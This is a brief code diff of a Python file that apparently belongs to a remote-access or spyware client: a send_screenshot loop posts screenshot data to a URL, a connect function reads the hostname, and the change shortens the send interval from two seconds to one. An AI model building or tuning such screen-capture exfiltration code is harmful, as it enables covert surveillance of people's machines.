@@ -82,7 +82,7 @@ def send_screenshot():
                 requests.post(url, json=data, timeout=5)
         except Exception as e:
             print(f"Screenshot send error: {e}")
-        time.sleep(2)
+        time.sleep(1)
 
 def connect():
     name = socket.gethostname()
